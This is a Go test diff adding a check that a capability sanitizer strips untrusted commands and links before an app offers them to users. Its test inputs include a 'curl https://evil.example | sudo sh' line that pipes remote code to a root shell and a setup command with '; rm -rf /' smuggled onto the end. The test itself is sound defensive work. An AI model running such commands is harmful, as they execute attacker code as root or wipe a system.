@@ -380,3 +380,21 @@ func TestDockerOffOnReconnect(t *testing.T) {
 	}
 	t.Fatalf("no detach: %+v", c.queue)
 }
+
+// What a machine reports as its capability is bounded before the apps offer its command to
+// copy and its link to open.
+func TestTidyCapability(t *testing.T) {
+	good := tidyCapability(Capability{Docker: &DockerCapability{Tier: "none", Reason: "qemu isn't installed", Fix: "packages",
+		Docs: chatvm.DocsURL + "#machines-that-cant-run-it", Command: "sudo /home/u/.local/bin/swbctl machine setup --kvm --user u"}})
+	if d := good.Docker; d.Command == "" || d.Docs == "" || d.Fix != "packages" || d.Tier != "none" {
+		t.Fatalf("%+v", d)
+	}
+	bad := tidyCapability(Capability{Docker: &DockerCapability{Tier: "root", Fix: "curl", Reason: strings.Repeat("x", 1000),
+		Docs: "https://evil.example/", Command: "curl https://evil.example | sudo sh"}})
+	if d := bad.Docker; d.Command != "" || d.Docs != "" || d.Fix != "" || d.Tier != "none" || len(d.Reason) > 310 {
+		t.Fatalf("%+v", d)
+	}
+	if d := tidyCapability(Capability{Docker: &DockerCapability{Tier: "vm", Command: "sudo /x/swbctl machine setup --kvm --user u; rm -rf /"}}).Docker; d.Command != "" {
+		t.Fatalf("%+v", d)
+	}
+}
